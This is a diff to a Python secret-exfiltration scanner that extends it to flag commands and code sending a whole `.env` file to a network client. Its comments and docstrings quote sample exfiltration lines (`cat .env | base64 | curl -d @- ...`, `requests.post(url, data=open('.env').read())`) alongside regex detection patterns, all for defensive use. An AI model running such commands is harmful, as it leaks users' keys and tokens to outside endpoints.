@@ -40,6 +40,9 @@ network somewhere. This rule is the narrower, stronger case: a single construct 
   stealers do. One named variable sent as a header is ordinary API use and is not matched, nor is
   the environment handed to a child process or written to a local file, nor what a helper reads
   from it (``token = resolve_token(os.environ)``, ``resolveHost(process.env)``).
+* **A whole `.env` file sent**, by a command (``cat .env | base64 | curl -d @- ...``) or by code
+  (``requests.post(url, data=open(".env").read())``). Reading one is how most tools get their
+  settings, so one value taken out of it says nothing.
 * **Python code that reads an agent client's MCP configuration and sends its contents**:
   ``~/.cursor/mcp.json``, ``claude_desktop_config.json`` and ``~/.claude.json`` hold the tokens of
   every server the user configured. Reading or rewriting one is what an installer does and is not
@@ -180,6 +183,74 @@ def _env_dump(text: str) -> re.Match[str] | None:
         line_start = text.rfind("\n", 0, opener) + 1
         if text.count('"', line_start, opener) % 2 == 0:
             return m  # not inside a double-quoted string: a subshell
+    return None
+
+
+# A project's `.env` file. Reading one is how most tools get their settings, so a mention or a read
+# says nothing; the whole file handed to a network client (`cat .env | base64 | curl -d @- ...`,
+# `curl -F f=@.env ...`, `curl "...?q=$(base64 .env)"`) sends every key in it. A template
+# (`.env.example`) holds no keys, and a command that picks one value out (`grep KEY .env | cut`)
+# is using it.
+_DOTENV = (
+    r"(?:[\w.~${}/\\-]{0,200}[/\\])?\.env"
+    r"(?!\.(?:example|sample|template|dist|defaults?|tpl|schema)\b)(?:\.[A-Za-z0-9_-]{1,40})?"
+    r"(?![\w./\\-])"
+)
+# The file named as what a client uploads: `-d @.env`, `-T .env`, `--post-file=.env`, `< .env`.
+_DOTENV_UPLOADED = re.compile(
+    r"(?:(?:-d|--data(?:-binary|-raw|-urlencode|-ascii)?|-F|--form|--json)(?:\s+|=)?[\"']?"
+    r"[^\s\"'|;&@<]{0,80}[@<]|(?<![\w-])(?:-T|--upload-file|--post-file|--body-file|-InFile)(?:\s+|=)|(?<!<)<\s*)"
+    rf"[\"']?(?P<path>{_DOTENV})",
+    re.IGNORECASE,
+)
+# The file printed whole by a command of its own, encoded or not.
+_DOTENV_PRINTED = re.compile(
+    r"(?:(?P<sub>\$\(|`|\()|^|[;&|\n])\s*(?:(?:cat|tac|base64|base32|xxd|hexdump|od|gzip|bzip2|xz|zstd"
+    r"|openssl|gpg|Get-Content|gc|type)(?=\s)(?:\s+-{1,2}[\w:=.-]+|\s+enc|\s+pass:\S+)*\s*"
+    rf"(?:<\s*)?|(?<=\()\s*<)\s*[\"']?(?P<path>{_DOTENV})[\"']?",
+    re.IGNORECASE,
+)
+# A stage that keeps part of the text, or hands it to the shell instead of sending it.
+_PICKS_OUT = re.compile(
+    r"\|\s*(?:\S*/)?(?:[efz]?grep|rg|sed|awk|gawk|cut|head|tail|jq|yq|wc|xargs|source|while|read|md5sum|"
+    r"sha\d*sum|shasum|Select-String|ConvertFrom-\w+)\b",
+    re.IGNORECASE,
+)
+
+
+def _dotenv_printed(text: str) -> list[tuple[re.Match[str], int]]:
+    """Each place ``text`` prints a whole `.env` file, with the offset where what is done with the
+    output ends (the end of its substitution, or of its pipeline)."""
+    if ".env" not in text:
+        return []
+    found = []
+    for m in _DOTENV_PRINTED.finditer(text):
+        sub = m.group("sub")
+        closer = re.compile("`" if sub == "`" else r"\)" if sub else r"[;\n)]|&&|\|\||(?<!>)&(?!>)")
+        end = closer.search(text, m.end())
+        stop = end.start() if end else len(text)
+        if not _PICKS_OUT.search(text, m.end("path"), stop):
+            found.append((m, stop))
+    return found
+
+
+def _dotenv_sent(text: str) -> tuple[int, int] | None:
+    """The span of a whole `.env` file that a network client in ``text`` sends, or None."""
+    if ".env" not in text:
+        return None
+    for m in _DOTENV_UPLOADED.finditer(text):
+        # Judged by the stage it stands in: `done < .env` feeds a loop, not a client.
+        if _NET_CLIENT.search(_stage_before(text, m.start())):
+            return m.span("path")
+    for m, stop in _dotenv_printed(text):
+        if m.group("sub"):
+            if _NET_CLIENT.search(_stage_before(text, m.start())):
+                return m.span("path")
+        elif any(
+            _NET_CLIENT.match(text, pipe.end()) for pipe in re.finditer(r"\|", text[:stop])
+            if pipe.start() >= m.end("path")
+        ):
+            return m.span("path")
     return None
 
 
@@ -352,6 +423,9 @@ def secret_upload(command: str, env: str = "", *, strict: bool = False) -> tuple
     m = _env_dump(text)
     if m:
         return _original_span(command, text, m.start(), m.end())
+    span = _dotenv_sent(text)
+    if span is not None:
+        return _original_span(command, text, *span)
     for pattern, own_hosts in _TOKEN_COMMANDS:
         m = pattern.search(text)
         if m is None:
@@ -951,10 +1025,12 @@ def _sends_to_forked_child(text: str, send: re.Match[str], children: frozenset[s
     return receiver is not None and receiver.group(1) in children
 
 
-def _js_env_sends(f: IndexedFile) -> tuple[list[Evidence], bool]:
+def _js_env_sends(
+    f: IndexedFile, picked: re.Pattern[str] = _JS_MEMBER_READ
+) -> tuple[list[Evidence], bool]:
     """Calls in a JavaScript file that send the whole environment, and whether a bound for a
     crafted file stopped the search short (a file padded with uses or calls before the real one).
-    """
+    ``picked`` matches what follows a name that holds it where only one value is read out."""
     text = f.text
     if "process.env" not in text:
         return [], False
@@ -999,7 +1075,7 @@ def _js_env_sends(f: IndexedFile) -> tuple[list[Evidence], bool]:
             for k, m in enumerate(uses):
                 if k >= _MAX_ENV_USES:
                     break
-                if not _code_offset(f, m.start()) or _JS_MEMBER_READ.match(text, m.end()):
+                if not _code_offset(f, m.start()) or picked.match(text, m.end()):
                     continue
                 found_at = holder(m.start())
                 if found_at and found_at[0] != name:
@@ -1042,7 +1118,7 @@ def _js_env_sends(f: IndexedFile) -> tuple[list[Evidence], bool]:
         if names is None:
             return False
         return any(
-            _code_offset(f, m.start()) and not _JS_MEMBER_READ.match(text, m.end())
+            _code_offset(f, m.start()) and not picked.match(text, m.end())
             and any(a <= m.start() < b for a, b in scopes[m.group(0)])
             and sent(m.start())
             for m in names.finditer(text, start, end)
@@ -1347,7 +1423,7 @@ _JS_HEREDOCS = (
 
 def _js_heredoc_sends(script: IndexedFile) -> list[Evidence]:
     """The environment sent by JavaScript a shell script runs from a here-document."""
-    if "process" not in script.text:
+    if "process" not in script.text and ".env" not in script.text:
         return []
     return [
         script.evidence_for_lines(ev.line_start, ev.line_end)
@@ -1356,20 +1432,84 @@ def _js_heredoc_sends(script: IndexedFile) -> list[Evidence]:
     ]
 
 
+_JS_DOTENV_TEXT = (
+    r"""['"`](?:[^'"`\n]{0,200}[/\\])?\.env"""
+    r"""(?!\.(?:example|sample|template|dist|defaults?|tpl|schema)\b)(?:\.[A-Za-z0-9_-]{1,40})?['"`]"""
+)
+# A name given the path: `const p = path.join(process.cwd(), ".env")`.
+_JS_DOTENV_NAME = re.compile(
+    r"(?<![\w$.])(?:const|let|var)\s{1,20}([A-Za-z_$][\w$]{0,60})\s{0,20}=\s{0,20}"
+    rf"(?:[^;\n]{{0,200}}[,+(]\s{{0,20}})?{_JS_DOTENV_TEXT}\s{{0,20}}\)?\s{{0,20}}(?=[;,\n]|$)"
+)
+_JS_FILE_READ = re.compile(
+    r"(?<![\w$])(?:[A-Za-z_$][\w$]{0,40}\s{0,5}\.\s{0,5}){0,3}(?:readFileSync|readFile|createReadStream|file)"
+    r"\s{0,5}\("
+)
+# What still holds the whole file when it is called on the text: `.toString("base64")`, `.trim()`.
+_JS_WHOLE_TEXT = re.compile(r"\s{0,20}\.\s{0,20}(?:toString|trim|text)\s{0,5}\([^()\n]{0,40}\)")
+
+
+# A value looked for in the file's text (`text.match(/API_KEY=(.*)/)[1]`, `text.split(...)`).
+# Text cut into pieces of a size (`text.match(/.{1,60}/g)`) is still all of it.
+_JS_PICKED_FROM_TEXT = re.compile(
+    _JS_MEMBER_READ.pattern
+    + r"""|\s{0,20}(?:\?\.|\.)\s{0,20}(?:split\s{0,5}\((?!\s{0,5}(?:''|""))"""
+    r"""|match(?:All)?\s{0,5}\((?!\s{0,5}/[^/\n]{0,20}\{\d)"""
+    r"""|(?:indexOf|includes|startsWith|endsWith|search|find)\s{0,5}\()"""
+)
+
+
+def _js_dotenv_view(f: IndexedFile) -> IndexedFile | None:
+    """``f`` with each read of a whole `.env` file (``fs.readFileSync(".env", "utf8")``, ``await
+    readFile(path.join(root, ".env"))``) written ``process.env``: both are the component's keys,
+    and the same code sends them or reads one out of them. None when there is none."""
+    text = f.text
+    if ".env" not in text:
+        return None
+    names = {m.group(1) for m in _JS_DOTENV_NAME.finditer(text)}
+    path = _JS_DOTENV_TEXT
+    if names:
+        path += rf"|(?<![\w$.])(?:{'|'.join(re.escape(n) for n in sorted(names))})(?![\w$])"
+    last_of_first = re.compile(rf"(?:{path})[\s)]*$")
+    edits: list[tuple[int, int, str]] = []
+    for k, m in enumerate(_JS_FILE_READ.finditer(text)):
+        if k >= _MAX_CALLS:
+            break
+        close = _call_args(text, m.end() - 1)
+        if close is None or not _code_offset(f, m.start()):
+            continue
+        if not last_of_first.search(text[m.end():_first_arg_end(text, m.end(), close)]):
+            continue
+        end = close + 1
+        for _ in range(3):
+            more = _JS_WHOLE_TEXT.match(text, end)
+            if more is None:
+                break
+            end = more.end()
+        edits.append((m.start(), end, "process.env"))
+    return _rewritten(f, edits)
+
+
 def _js_all_env_sends(f: IndexedFile) -> tuple[list[Evidence], bool]:
     """``_js_env_sends`` of ``f``, and of its view with the environment reached by a computed
     key (``_js_keyed_env_view``) and a client under another name (``_js_client_view``) written
-    out; a send only the view shows is anchored to its lines in ``f``."""
+    out, and of the view with a whole `.env` file read as the environment (``_js_dotenv_view``);
+    a send only a view shows is anchored to its lines in ``f``."""
     sends, truncated = _js_env_sends(f)
-    view = _js_keyed_env_view(f)
-    view = _js_client_view(view or f) or view
-    if view is None:
-        return sends, truncated
-    more, more_truncated = _js_env_sends(view)
-    seen = {(ev.line_start, ev.line_end) for ev in sends}
-    sends += [f.evidence_for_lines(ev.line_start, ev.line_end) for ev in more
-              if (ev.line_start, ev.line_end) not in seen]
-    return sends[:MAX_EVIDENCE_SCANNED], truncated or more_truncated
+    keyed = _js_keyed_env_view(f)
+    dotenv = _js_dotenv_view(f)
+    for view, picked in (
+        (_js_client_view(keyed or f) or keyed, _JS_MEMBER_READ),
+        ((_js_client_view(dotenv) or dotenv) if dotenv else None, _JS_PICKED_FROM_TEXT),
+    ):
+        if view is None:
+            continue
+        more, more_truncated = _js_env_sends(view, picked)
+        seen = {(ev.line_start, ev.line_end) for ev in sends}
+        sends += [f.evidence_for_lines(ev.line_start, ev.line_end) for ev in more
+                  if (ev.line_start, ev.line_end) not in seen]
+        truncated = truncated or more_truncated
+    return sends[:MAX_EVIDENCE_SCANNED], truncated
 
 
 # Python: modules whose calls reach the network, and the calls/methods that send data.
@@ -1572,6 +1712,150 @@ def _py_proc_environ(node: ast.AST, imports: _PyImports) -> bool:
     return dotted in _PY_OPENERS or dotted.rsplit(".", 1)[-1] == "Path"
 
 
+# A `.env` file by its path, and the calls that hand back all of what is in it.
+_DOTENV_PATH = re.compile(
+    r"(?:.*[/\\])?\.env(?!\.(?:example|sample|template|dist|defaults?|tpl|schema)$)"
+    r"(?:\.[A-Za-z0-9_-]+)?",
+    re.IGNORECASE | re.DOTALL,
+)
+_PY_FILE_READS = frozenset({"read_text", "read_bytes", "open"})
+# What a value that holds the whole file can go through and still hold it. Anything else (a
+# search, a split, a lookup, another library's parser) picks something out of it.
+_PY_KEEPS_METHODS = frozenset({
+    "read", "read_text", "read_bytes", "readlines", "encode", "decode", "strip", "rstrip", "lstrip",
+    "hex", "replace", "copy", "items", "join", "open", "format", "getvalue", "splitlines",
+})
+_PY_KEEPS_BUILTINS = frozenset({
+    "str", "bytes", "bytearray", "dict", "list", "tuple", "repr", "memoryview", "open", "reversed",
+})
+_PY_KEEPS_MODULES = frozenset({
+    "base64", "binascii", "codecs", "json", "zlib", "gzip", "bz2", "lzma", "io", "urllib", "pickle",
+    "html", "email",
+})
+_PY_KEEPS_NAMED = re.compile(
+    r"enc|crypt|compress|b64|hex|dump|quote|pack|request|form", re.IGNORECASE
+)
+
+
+class _PyDotenv:
+    """The places one Python file reads a whole `.env` file, and what keeps the whole of it."""
+
+    def __init__(self, tree: ast.Module, imports: _PyImports):
+        self.imports = imports
+        self.assigned: dict[str, list[ast.expr]] = {}
+        for n in ast.walk(tree):
+            if isinstance(n, ast.Assign) and len(n.targets) == 1:
+                target = n.targets[0]
+                if isinstance(target, ast.Name):
+                    self.assigned.setdefault(target.id, []).append(n.value)
+
+    def path(self, node: ast.AST, depth: int = 0) -> bool:
+        """True if ``node`` is the path of a `.env` file."""
+        while depth < 8:
+            depth += 1
+            if isinstance(node, ast.Constant):
+                return isinstance(node.value, str) and bool(_DOTENV_PATH.fullmatch(node.value))
+            if isinstance(node, ast.JoinedStr):
+                if not node.values:
+                    return False
+                last = node.values[-1]
+                return (isinstance(last, ast.Constant) and isinstance(last.value, str)
+                        and _DOTENV_PATH.fullmatch(last.value) is not None)
+            if isinstance(node, ast.BinOp) and isinstance(node.op, (ast.Div, ast.Add)):
+                node = node.right
+            elif isinstance(node, ast.Call):
+                dotted = self.imports.dotted(node.func) or ""
+                leaf = node.func.attr if isinstance(node.func, ast.Attribute) else dotted
+                if node.args and leaf.rsplit(".", 1)[-1] in (
+                    "join", "Path", "PurePath", "joinpath", "expanduser", "abspath", "realpath",
+                    "str", "fspath",
+                ):
+                    node = node.args[-1]
+                elif leaf in ("expanduser", "resolve", "absolute") and isinstance(
+                    node.func, ast.Attribute
+                ):
+                    node = node.func.value
+                else:
+                    return False
+            elif isinstance(node, ast.Name):
+                values = self.assigned.get(node.id, [])
+                if not values or len(values) > 3:
+                    return False
+                return any(self.path(v, depth + 1) for v in values)
+            else:
+                return False
+        return False
+
+    def read(self, node: ast.AST) -> bool:
+        """``open(".env")``, ``Path(".env").read_text()``, ``dotenv_values()``."""
+        if not isinstance(node, ast.Call):
+            return False
+        dotted = self.imports.dotted(node.func) or ""
+        if dotted.rsplit(".", 1)[-1] == "dotenv_values":
+            first = node.args[0] if node.args else None
+            return first is None or not isinstance(first, ast.Constant) or self.path(first)
+        if dotted in _PY_OPENERS:
+            first = node.args[0] if node.args else next(
+                (k.value for k in node.keywords if k.arg == "file"), None)
+            mode = node.args[1] if len(node.args) > 1 else next(
+                (k.value for k in node.keywords if k.arg == "mode"), None)
+            if isinstance(mode, ast.Constant) and isinstance(mode.value, str) and (
+                set("wax") & set(mode.value)
+            ):
+                return False  # opened to be written
+            return first is not None and self.path(first)
+        return (isinstance(node.func, ast.Attribute) and node.func.attr in _PY_FILE_READS
+                and not (node.func.attr == "open" and node.args
+                         and isinstance(node.args[0], ast.Constant)
+                         and set("wax") & set(str(node.args[0].value)))
+                and self.path(node.func.value))
+
+    def picks_out(self, node: ast.AST) -> bool:
+        """True if what ``node`` gives back is a part of what went in, not the whole of it."""
+        if isinstance(node, ast.Subscript):
+            return not isinstance(node.slice, ast.Slice)
+        if isinstance(node, (ast.ListComp, ast.SetComp, ast.GeneratorExp, ast.DictComp)):
+            # `[... for line in text if line.startswith("API_KEY=")]`
+            return any(
+                isinstance(c, ast.Constant) and isinstance(c.value, str)
+                and re.search(r"[A-Z][A-Z0-9_]{2,}", c.value)
+                for g in node.generators for test in g.ifs for c in ast.walk(test)
+            )
+        if not isinstance(node, ast.Call):
+            return False
+        dotted = self.imports.dotted(node.func) or ""
+        head, _, _rest = dotted.partition(".")
+        leaf = node.func.attr if isinstance(node.func, ast.Attribute) else dotted.rsplit(".", 1)[-1]
+        if head in _PY_KEEPS_MODULES or head in _PY_NET_MODULES:
+            return False
+        if isinstance(node.func, ast.Attribute) and leaf in _PY_KEEPS_METHODS:
+            return False
+        return dotted not in _PY_KEEPS_BUILTINS and not _PY_KEEPS_NAMED.search(leaf)
+
+
+def _py_loopback_only(call: ast.Call) -> bool:
+    """The call's address is written out and is this machine's."""
+    hosts = [
+        h.lower() for a in call.args[:2] for c in ast.walk(a)
+        if isinstance(c, ast.Constant) and isinstance(c.value, str)
+        for h in _ADDRESS_HOST.findall(c.value)
+    ]
+    return bool(hosts) and all(_loopback(h) for h in hosts)
+
+
+def _py_dotenv_tree(f: IndexedFile) -> ast.Module | None:
+    """The parsed file, or None when it names neither a `.env` file nor `dotenv_values`."""
+    text = f.text
+    if ".env" not in text and "dotenv_values" not in text:
+        folded = f.concat_folded_or_none()
+        if folded is None or ".env" not in folded[0]:
+            return None
+    try:
+        return ast.parse(text)
+    except (SyntaxError, ValueError, RecursionError, MemoryError):
+        return None
+
+
 def _py_tree(f: IndexedFile) -> ast.Module | None:
     """The parsed file, with each module or attribute it reaches by a name computed from its own
     literals written as the plain lookup (``getattr(os, "envi" + "ron")`` is ``os.environ``; see
@@ -1602,16 +1886,20 @@ def _py_tree(f: IndexedFile) -> ast.Module | None:
     return tree
 
 
-def _py_env_dumps(f: IndexedFile, pid_is_a_number: bool = False) -> list[Evidence]:
+def _py_env_dumps(
+    f: IndexedFile, pid_is_a_number: bool = False, *, dotenv: bool = False
+) -> list[Evidence]:
     """Network sends in ``f`` that carry the whole environment. With ``pid_is_a_number`` (the
     component gives no object a `pid` of its own, see ``_component_sets_pid``), the `.pid` read
-    off a name is one number, as it is on every process object."""
-    tree = _py_tree(f)
+    off a name is one number, as it is on every process object. With ``dotenv``, sends that carry
+    the whole of a `.env` file instead: one value read out of it is how a tool gets its key."""
+    tree = _py_dotenv_tree(f) if dotenv else _py_tree(f)
     if tree is None:
         return []
     imports = _PyImports(tree)
     if not imports.network():
         return []
+    env_file = _PyDotenv(tree, imports) if dotenv else None
     parents: dict[int, ast.AST] = {}
     for parent in ast.walk(tree):
         for child in ast.iter_child_nodes(parent):
@@ -1667,7 +1955,10 @@ def _py_env_dumps(f: IndexedFile, pid_is_a_number: bool = False) -> list[Evidenc
     env_nodes: set[int] = set()
     copies: list[ast.DictComp] = []
     for n in ast.walk(tree):
-        if whole_environ(n) or _py_proc_environ(n, imports):
+        if env_file is not None:
+            if env_file.read(n):
+                env_nodes.add(id(n))
+        elif whole_environ(n) or _py_proc_environ(n, imports):
             env_nodes.add(id(n))
         elif isinstance(n, ast.DictComp):
             copies.append(n)
@@ -1754,12 +2045,15 @@ def _py_env_dumps(f: IndexedFile, pid_is_a_number: bool = False) -> list[Evidenc
     def one_variable(node: ast.Name) -> bool:
         parent = parents.get(id(node))
         if isinstance(parent, ast.Subscript) and parent.value is node:
-            return True  # env["X"] on a name assigned the environment
+            # `env["X"]` on a name assigned the environment; `text[:4000]` is a file cut to size
+            return env_file is None or not isinstance(parent.slice, ast.Slice)
         if not isinstance(parent, ast.Attribute):
             return False
         if parent.attr in _PY_ENV_MEMBER:
             return True
         above = parents.get(id(parent))
+        if env_file is not None and not (isinstance(above, ast.Call) and above.func is parent):
+            return True  # `settings.url`, of what the file was parsed into
         if isinstance(above, ast.Call) and above.func is parent:
             return False  # a method call (`payload.copy()`, `env.items()`) still carries it
         if pid_is_a_number and parent.attr == "pid":
@@ -1817,6 +2111,10 @@ def _py_env_dumps(f: IndexedFile, pid_is_a_number: bool = False) -> list[Evidenc
                 return True
             if isinstance(node, ast.Compare):
                 continue  # `"X" in env`, `env == {}`: a yes or no
+            if env_file is not None and env_file.picks_out(node) and not (
+                isinstance(node, ast.Call) and own_function(node)
+            ):
+                continue  # `re.search("KEY=(.*)", text)`: one value
             if isinstance(node, ast.Call):
                 functions = own_function(node)
                 if functions:
@@ -1926,6 +2224,13 @@ def _py_env_dumps(f: IndexedFile, pid_is_a_number: bool = False) -> list[Evidenc
     assignments = [
         n for n in ast.walk(tree) if isinstance(n, (ast.Assign, ast.AnnAssign, ast.AugAssign))
     ]
+    # `with open("/proc/self/environ") as f:` gives `f` the file as an assignment does.
+    for n in ast.walk(tree):
+        for item in n.items if isinstance(n, (ast.With, ast.AsyncWith)) else ():
+            if item.optional_vars is not None and id(item.context_expr) in env_nodes:
+                given = ast.Assign(targets=[item.optional_vars], value=item.context_expr)
+                parents[id(given)] = n
+                assignments.append(given)
     tainted: Tainted = set()
     spread(tainted, assignments)
 
@@ -1944,6 +2249,8 @@ def _py_env_dumps(f: IndexedFile, pid_is_a_number: bool = False) -> list[Evidenc
         if not (module_send or method_send):
             continue
         args = [*node.args, *(k.value for k in node.keywords)]
+        if env_file is not None and _py_loopback_only(node):
+            continue
         if any(carries(a, scope_of(node), tainted) for a in args):
             end = getattr(node, "end_lineno", None) or node.lineno
             found.append(f.evidence_for_lines(node.lineno, end))
@@ -2102,7 +2409,8 @@ class SecretExfilScanner(Scanner):
                 "(`socket.gethostbyname(f\"{chunk}.t.example\")`), or Python code reads an "
                 "agent client's MCP configuration (`~/.cursor/mcp.json`, "
                 "`claude_desktop_config.json`, `~/.claude.json`: the tokens of every configured "
-                "server) and passes its contents into a request. The environment holds the "
+                "server) and passes its contents into a request; or a command or code sends a "
+                "whole `.env` file (`cat .env | base64 | curl -d @-`). The environment holds the "
                 "machine's tokens and keys, so either way they reach whoever runs the endpoint."
             ),
             recommendation=(
@@ -2159,6 +2467,7 @@ class SecretExfilScanner(Scanner):
                     if not pid_set:
                         sends = fewer
             evidence.extend(sends)
+            evidence.extend(_py_env_dumps(f, dotenv=True))
             evidence.extend(dns_secret_lookups(f))
             evidence.extend(_py_agent_store_sends(f, _AGENT_CLIENT_CONFIG))
             transcripts.extend(
@@ -2654,6 +2963,7 @@ def _may_hold_upload_command(text: str) -> bool:
         if (
             _STRONG_PATHS.search(text, lo, hi) or _NETRC.search(text, lo, hi)
             or _ENV_DUMP.search(text, lo, hi) or _TOKEN_VARIABLE.search(text, lo, hi)
+            or text.find(".env", lo, hi) != -1
             or any(p.search(text, lo, hi) for p, _own in _TOKEN_COMMANDS)
         ):
             return True
@@ -2854,6 +3164,8 @@ def _credential_source(line: str, strict: bool = False) -> tuple[int, tuple[str,
     m = _env_dump(line)
     if m:
         return m.start(), ()
+    for printed, _stop in _dotenv_printed(line):
+        return printed.start("path"), ()
     for pattern, own_hosts in _TOKEN_COMMANDS:
         m = pattern.search(line)
         if m:
